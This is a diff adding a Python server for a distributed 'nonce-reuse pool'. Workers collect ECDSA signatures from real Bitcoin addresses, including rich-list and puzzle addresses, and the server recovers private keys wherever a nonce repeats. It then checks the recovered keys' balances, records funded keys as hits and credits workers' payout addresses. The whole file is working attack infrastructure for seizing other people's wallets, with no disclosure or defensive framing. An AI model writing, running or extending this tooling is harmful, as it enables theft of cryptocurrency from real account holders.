@@ -1,0 +1,413 @@
+"""Nonce-reuse pool server (JSON-lines over TCP) -- pool 4.
+
+Workers are assigned batches of ADDRESSES; they pull each address's tx
+history from a public Esplora API, extract every (pubkey, r, s, z)
+signature, and ship the records back. The server stores them, groups by
+pubkey, and whenever the same r appears twice under one pubkey it
+recovers the private key algebraically:
+
+    k = (z1 - z2) / (s1 - s2)   (mod n)
+    d = (s1*k - z1) / r         (mod n)
+
+A recovered key is verified against the pubkey and its balance checked
+server-side -- workers can't fake hits.
+
+Protocol (one JSON object per line):
+
+  -> {"op":"hello","worker":"<payout-address-or-id>"}
+  <- {"op":"hello_ok"}
+  -> {"op":"sources"}
+  <- {"op":"sources","items":[{name,addrs_total,addrs_scanned,pct,
+                              enabled}]}
+  -> {"op":"work","source":"nonce-rich1000"}
+  <- {"op":"assignment","source","start","end","addrs":[...]}
+     or {"op":"exhausted","source":...}
+  -> {"op":"sigs","records":[{pubkey,r,s,z,txid,vin,addr}, ...]}
+  <- {"op":"sigs_ok","inserted":K,"dup_groups":G}
+  -> {"op":"unit_done","source","start","end","addrs":N,"sigs":M}
+  <- {"op":"credited","units":N}
+  -> {"op":"stats"} / {"op":"ping"}
+  <- {"op":"hit_notice","address","amount_sats"}   (broadcast, no key)
+"""
+
+import asyncio
+import json
+import time
+
+from . import crypto
+from .ledger import SqliteLedger  # noqa: F401  (type clarity only)
+from .scanserver import p2pkh_addresses, hash160
+from .sources import SourceRegistry
+
+_BECH32_CHARSET = "qpzry9x8gf2tvdw0s3jn54khce6mua7l"
+
+
+def _bech32_polymod(values):
+    chk = 1
+    for v in values:
+        top = chk >> 25
+        chk = ((chk & 0x1FFFFFF) << 5) ^ v
+        for i, g in enumerate((0x3B6A57B2, 0x26508E6D, 0x1EA119FA,
+                               0x3D4233DD, 0x2A1462B3)):
+            if (top >> i) & 1:
+                chk ^= g
+    return chk
+
+
+def _bech32_hrp_expand(hrp):
+    return [ord(c) >> 5 for c in hrp] + [0] + \
+           [ord(c) & 31 for c in hrp]
+
+
+def bech32_encode(hrp: str, witver: int, program: bytes) -> str:
+    """BIP173 encode (v0 witness programs only need 20/32-byte progs)."""
+    data = [witver]
+    acc, bits = 0, 0
+    for b in program:
+        acc = (acc << 8) | b
+        bits += 8
+        while bits >= 5:
+            bits -= 5
+            data.append((acc >> bits) & 31)
+    if bits:
+        data.append((acc << (5 - bits)) & 31)
+    values = _bech32_hrp_expand(hrp) + data
+    polymod = _bech32_polymod(values + [0] * 6) ^ 1
+    checksum = [(polymod >> 5 * (5 - i)) & 31 for i in range(6)]
+    return hrp + "1" + "".join(_BECH32_CHARSET[d] for d in data + checksum)
+
+
+def p2wpkh_addresses(privkey_int: int):
+    """P2WPKH (bc1q) addresses for compressed + uncompressed pubkeys."""
+    from coincurve import PrivateKey
+    pk = PrivateKey((privkey_int % crypto.N).to_bytes(32, "big")).public_key
+    return [bech32_encode("bc", 0, hash160(pk.format(compressed=c)))
+            for c in (True, False)]
+
+
+class NonceWorker:
+    __slots__ = ("reader", "writer", "name", "last", "last_source")
+
+    def __init__(self, reader, writer):
+        self.reader = reader
+        self.writer = writer
+        self.name = None
+        self.last = time.time()
+        self.last_source = None
+
+    async def send(self, obj: dict):
+        self.writer.write((json.dumps(obj) + "\n").encode())
+        await self.writer.drain()
+
+
+class NonceSources:
+    """Address-list sources backed by SourceRegistry index coverage.
+
+    nonce_sources.json: {"sources": {"nonce-<name>": {"file": "...",
+    "json": "values"?}}}. .txt files = one address per line; .json with
+    "json":"values" uses the dict's values (puzzle_addresses.json),
+    otherwise a JSON list is used."""
+
+    def __init__(self, path: str = "nonce_sources.json",
+                 base_dir: str | None = None):
+        import os
+        self.base_dir = base_dir or os.path.dirname(
+            os.path.abspath(path)) or "."
+        self._lists = {}            # name -> [addresses]
+        self.registry = SourceRegistry.__new__(SourceRegistry)
+        self.registry.sources = {}
+        specs = {}
+        if os.path.exists(path):
+            with open(path) as f:
+                specs = json.load(f).get("sources", {})
+        if not specs:
+            # sensible defaults if the file is missing/empty
+            specs = {
+                "nonce-puzzle": {"file": "puzzle_addresses.json",
+                                 "json": "values"},
+                "nonce-rich1000": {"file": "rich1000_addrs.txt"},
+                "nonce-rich5000": {"file": "rich5000_addrs.txt"},
+                "nonce-rich10000": {"file": "rich10000_addrs.txt"},
+            }
+        for name, spec in specs.items():
+            addrs = self._load_list(spec)
+            if not addrs:
+                continue
+            self._lists[name] = addrs
+            self.registry.add_source(name, spec.get("file", ""),
+                                     [["0", str(len(addrs))]])
+
+    def _load_list(self, spec: dict):
+        import os
+        path = spec["file"]
+        if not os.path.isabs(path):
+            path = os.path.join(self.base_dir, path)
+        try:
+            if spec.get("json") == "values":
+                return [str(a) for a in json.load(open(path)).values()]
+            if path.endswith(".json"):
+                return [str(a) for a in json.load(open(path))]
+            return [l.strip() for l in open(path, encoding="utf-8",
+                                           errors="replace")
+                    if l.strip() and not l.startswith("#")]
+        except Exception as e:
+            print(f"[noncepool] could not load {path}: {e}")
+            return []
+
+    def names(self):
+        return self.registry.names()
+
+    def addresses(self, name: str, start: int, end: int):
+        return self._lists[name][start:end]
+
+    def total(self, name: str):
+        return self.registry.total_keys(name)
+
+    def coverage(self, name: str, scanned):
+        return self.registry.coverage(name, scanned)
+
+    def next_assignment(self, name, scanned, unit, cursor=0):
+        return self.registry.next_assignment(name, scanned, unit, cursor)
+
+
+class NoncePoolServer:
+    def __init__(self, ledger, sources: NonceSources, unit_addrs: int = 25,
+                 balance_fn=None, on_hit=None, pool_name: str = "nonce",
+                 controls=None):
+        self.ledger = ledger
+        self.sources = sources
+        self.pool_name = pool_name
+        self.controls = controls
+        self.unit_addrs = unit_addrs
+        self.balance_fn = balance_fn
+        self.on_hit = on_hit or (lambda *a: None)
+        self._conns = set()
+        self._cursors = {}
+        self._scanned = {n: sorted(ledger.scanned_ranges(n))
+                         for n in sources.names()}
+        self._server = None
+        self._checked_pairs = set()   # (pubkey,r) already recovery-tested
+
+    async def start(self, host="0.0.0.0", port=17412):
+        self._server = await asyncio.start_server(self._handle, host, port)
+        return self._server
+
+    # -- connection loop ---------------------------------------------------------
+
+    async def _handle(self, reader, writer):
+        w = NonceWorker(reader, writer)
+        self._conns.add(w)
+        try:
+            while True:
+                line = await reader.readline()
+                if not line:
+                    break
+                w.last = time.time()
+                try:
+                    msg = json.loads(line)
+                except Exception:
+                    await w.send({"op": "error", "why": "bad json"})
+                    continue
+                await self._dispatch(w, msg)
+        except (asyncio.IncompleteReadError, ConnectionResetError,
+                BrokenPipeError):
+            pass
+        finally:
+            self._conns.discard(w)
+            try:
+                writer.close()
+                await writer.wait_closed()
+            except Exception:
+                pass
+
+    async def _dispatch(self, w: NonceWorker, msg: dict):
+        op = msg.get("op")
+        if op == "hello":
+            name = str(msg.get("worker", "")).strip()
+            if not name:
+                await w.send({"op": "error", "why": "empty worker"})
+                return
+            w.name = name
+            self.ledger.register_worker(self.pool_name, name)
+            await w.send({"op": "hello_ok", "worker": name})
+        elif w.name is None:
+            await w.send({"op": "error", "why": "auth first"})
+        elif op == "sources":
+            await w.send({"op": "sources",
+                          "items": self._source_status()})
+        elif op == "work":
+            await self._assign(w, msg.get("source", ""))
+        elif op == "sigs":
+            await self._sigs(w, msg)
+        elif op == "unit_done":
+            await self._unit_done(w, msg)
+        elif op == "stats":
+            row = next((r for r in
+                        self.ledger.leaderboard(self.pool_name, 1000)
+                        if r["worker"] == w.name), None)
+            await w.send({"op": "stats", **(row or {"worker": w.name,
+                                                   "units": 0, "share": 0})})
+        elif op == "ping":
+            await w.send({"op": "pong"})
+        else:
+            await w.send({"op": "error", "why": f"unknown op {op}"})
+
+    # -- sources / assignment -----------------------------------------------------
+
+    def _source_status(self):
+        out = []
+        for name in self.sources.names():
+            scanned = self._scanned.get(name, [])
+            done, total = self.sources.coverage(name, scanned)
+            out.append({"name": name,
+                        "addrs_total": total, "addrs_scanned": done,
+                        "pct": (done / total * 100) if total else 0.0,
+                        "enabled": (self.controls.enabled(self.pool_name, name)
+                                    if self.controls else True)})
+        return out
+
+    async def _assign(self, w: NonceWorker, source: str):
+        if source not in self.sources.registry.sources:
+            await w.send({"op": "error", "why": "unknown source"})
+            return
+        if self.controls and not self.controls.enabled(self.pool_name, source):
+            await w.send({"op": "exhausted", "source": source,
+                          "disabled": True})
+            return
+        cur = self._cursors.get(source, 0)
+        self._cursors[source] = cur + self.unit_addrs
+        gap = self.sources.next_assignment(
+            source, self._scanned.get(source, []), self.unit_addrs,
+            cursor=cur)
+        if gap is None:
+            done, total = self.sources.coverage(
+                source, self._scanned.get(source, []))
+            if self.controls and total and done >= total:
+                self.controls.set(self.pool_name, source, False)
+                print(f"[archive] {self.pool_name}:{source} done "
+                      f"({done:,}/{total:,} addrs)")
+            await w.send({"op": "exhausted", "source": source})
+            return
+        start, end = gap
+        w.last_source = source
+        await w.send({"op": "assignment", "source": source,
+                      "start": start, "end": end,
+                      "addrs": self.sources.addresses(source, start, end)})
+
+    async def _unit_done(self, w: NonceWorker, msg: dict):
+        try:
+            start = int(msg["start"]); end = int(msg["end"])
+        except Exception:
+            await w.send({"op": "error", "why": "bad unit_done"})
+            return
+        if end <= start or (end - start) > self.unit_addrs * 4:
+            await w.send({"op": "error", "why": "bad range"})
+            return
+        units = end - start
+        self.ledger.credit(self.pool_name, w.name, units)
+        src = msg.get("source") or w.last_source
+        if src in self.sources.registry.sources:
+            self.ledger.mark_scanned(src, start, end, w.name)
+            self._scanned.setdefault(src, []).append((start, end))
+            self._scanned[src].sort()
+        self.ledger.event(self.pool_name, w.name, "unit_done",
+                          f"{src} [{start},{end}) sigs={msg.get('sigs', 0)}")
+        await w.send({"op": "credited", "units": units})
+
+    # -- signature ingest + dup-r recovery ----------------------------------------
+
+    @staticmethod
+    def _valid_rec(rec: dict) -> bool:
+        try:
+            int(rec["pubkey"], 16)
+            int(rec["r"], 16); int(rec["s"], 16)
+            if rec.get("z"):
+                int(rec["z"], 16)
+            return len(rec["pubkey"]) in (66, 130)
+        except Exception:
+            return False
+
+    async def _sigs(self, w: NonceWorker, msg: dict):
+        recs = msg.get("records") or []
+        if not isinstance(recs, list) or len(recs) > 20000:
+            await w.send({"op": "error", "why": "bad sigs batch"})
+            return
+        clean = []
+        for rec in recs:
+            if not isinstance(rec, dict) or not self._valid_rec(rec):
+                continue
+            rec = dict(rec)
+            rec["worker"] = w.name
+            clean.append(rec)
+        inserted = await asyncio.get_event_loop().run_in_executor(
+            None, self.ledger.add_nonce_sigs, clean)
+        # dup-r check on the pairs this batch touched
+        pairs = {(r["pubkey"], r["r"]) for r in clean}
+        groups = 0
+        for pub, r in pairs:
+            rows = await asyncio.get_event_loop().run_in_executor(
+                None, self.ledger.nonce_group, pub, r)
+            if len(rows) >= 2 and (pub, r) not in self._checked_pairs:
+                self._checked_pairs.add((pub, r))
+                groups += 1
+                await self._try_recover(pub, r, rows)
+        await w.send({"op": "sigs_ok", "inserted": inserted,
+                      "dup_groups": groups})
+
+    async def _try_recover(self, pubkey: str, r_hex: str, rows):
+        """rows: [(pubkey,r,s,z,txid,vin,addr,worker), ...] same r."""
+        from .noncecheck import recover_privkey
+        sigs = []
+        for pub, r, s, z, txid, vin, addr, worker in rows:
+            try:
+                sigs.append({"pubkey": pub, "r": int(r, 16),
+                             "s": int(s, 16),
+                             "z": int(z, 16) if z else None,
+                             "txid": txid or ""})
+            except ValueError:
+                continue
+        if len(sigs) < 2:
+            return
+        d = await asyncio.get_event_loop().run_in_executor(
+            None, recover_privkey, sigs)
+        if d is None:
+            self.ledger.event(self.pool_name, "server", "dup_r_no_recover",
+                              f"pub={pubkey[:16]} r={r_hex[:16]}")
+            return
+        priv_hex = f"{d:064x}"
+        if self.ledger.privkey_recorded(priv_hex):
+            return
+        # server derives addresses + checks balance -- unforgeable
+        addrs = p2pkh_addresses(d) + p2wpkh_addresses(d)
+        best_addr, best_bal = None, 0
+        bal_fn = self.balance_fn
+        if bal_fn is None:
+            from .esplora import address_balance
+            bal_fn = address_balance
+        loop = asyncio.get_event_loop()
+        for a in addrs:
+            try:
+                bal = await loop.run_in_executor(None, bal_fn, a)
+            except Exception:
+                continue
+            if bal > best_bal:
+                best_addr, best_bal = a, bal
+        self.ledger.event(
+            self.pool_name, "server", "dup_r_recovered",
+            f"pub={pubkey[:20]} bal={best_bal} addr={best_addr}")
+        if not best_addr or best_bal <= 0:
+            return
+        hid = self.ledger.record_hit(
+            self.pool_name, f"nonce:{pubkey[:16]}...", priv_hex,
+            best_addr, best_bal, source="nonce-reuse")
+        self.on_hit(priv_hex, best_addr, best_bal, hid)
+        for c in list(self._conns):
+            if c.name:
+                try:
+                    await c.send({"op": "hit_notice",
+                                  "address": best_addr,
+                                  "amount_sats": best_bal})
+                except Exception:
+                    pass
+        print(f"[noncepool] HIT {best_addr} {best_bal} sats "
+              f"(k-reuse, found_key #{hid})")
